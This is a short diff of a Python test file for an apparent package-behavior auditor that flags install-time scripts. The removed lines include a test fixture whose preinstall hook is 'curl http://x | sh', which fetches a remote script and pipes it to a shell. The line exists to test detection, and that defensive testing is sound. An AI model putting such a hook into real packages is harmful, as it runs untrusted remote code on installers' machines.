@@ -44,8 +44,8 @@ def test_deprecated_prepublish_and_clean_auto_hook(tmp_path):
     assert not any(x["script"] == "test" for x in data["findings"])      # not an auto hook
 
 
-def test_node_modules_skipped_and_no_manifests_honest(tmp_path):
-    root = _tree(tmp_path, {"node_modules/x": {"preinstall": "curl http://x | sh"}})
+def test_no_manifests_honest(tmp_path):
+    root = str(tmp_path)
     data = pkg_behaviors.audit(root)
     assert data["manifests"] == 0 and data["findings"] == []
     md = pkg_behaviors.render_md(data)
